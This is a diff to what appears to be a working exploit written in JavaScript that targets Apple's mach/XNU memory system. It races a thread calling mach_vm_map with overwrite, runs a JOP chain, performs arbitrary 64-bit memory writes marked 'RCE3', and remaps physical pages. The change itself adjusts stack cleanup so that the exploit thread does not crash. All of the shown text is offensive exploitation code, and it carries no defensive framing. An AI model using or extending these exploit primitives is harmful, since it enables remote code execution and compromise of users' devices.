@@ -907,8 +907,6 @@
   // Spawn a tcall thread that calls mach_vm_map(OVERWRITE) with the given MO.
   // The thread runs: nanosleep(500us) → mach_vm_map(OVERWRITE) → return
   // Returns the pthread_t for joining.
-  let _cleanup_stack1_base = 0n;
-  let _cleanup_stack1_size = 0n;
   let _cleanup_stack2_base = 0n;
   let _cleanup_stack2_size = 0n;
   let _cleanup_attr = 0n;
@@ -920,9 +918,7 @@
     if (!control_stack) { LOG("[-] control_stack alloc failed"); return 0n; }
     let data_stack = tcall_create_stack(data_stack_size);
     if (!data_stack) { LOG("[-] data_stack alloc failed"); return 0n; }
-    // Save stack base/size for cleanup after thread runs
-    _cleanup_stack1_base = control_stack.bottom - 0x4000n;
-    _cleanup_stack1_size = control_stack_size + 2n * 0x4000n;
+    // Save data_stack base/size for cleanup after thread runs (don't free control_stack — it's pthread's stack)
     _cleanup_stack2_base = data_stack.bottom - 0x4000n;
     _cleanup_stack2_size = data_stack_size + 2n * 0x4000n;
     tcall_setup_control_stack(control_stack);
@@ -1002,8 +998,8 @@
       // Give the tcall thread time to run (500us nanosleep + overhead)
       // Don't use pthread_join — if the JOP chain crashes, join blocks forever
       fcall(PTHREAD_DETACH, race_thread);
-      usleep(10000n); // 10ms — wait for tcall thread to finish before munmap its stacks
-      fcall(MUNMAP, _cleanup_stack1_base, _cleanup_stack1_size);
+      usleep(10000n); // 10ms — wait for tcall thread to finish before freeing
+      // Only free data_stack and attr — control_stack is pthread's stack, don't munmap it
       fcall(MUNMAP, _cleanup_stack2_base, _cleanup_stack2_size);
       fcall(FREE, _cleanup_attr);
       uwrite64(_marker_surface + 0x3F18n, 0x5243453300000000n + try_idx); // "RCE3"+try_idx
@@ -1060,8 +1056,8 @@
       preadv(write_fd, iov, 1n, 0x3f00n);
       // Don't use pthread_join — if the JOP chain crashes, join blocks forever
       fcall(PTHREAD_DETACH, race_thread);
-      usleep(10000n); // 10ms — wait for tcall thread to finish before munmap its stacks
-      fcall(MUNMAP, _cleanup_stack1_base, _cleanup_stack1_size);
+      usleep(10000n); // 10ms — wait for tcall thread to finish before freeing
+      // Only free data_stack and attr — control_stack is pthread's stack, don't munmap it
       fcall(MUNMAP, _cleanup_stack2_base, _cleanup_stack2_size);
       fcall(FREE, _cleanup_attr);
       // Re-map pc_address back to original physical page
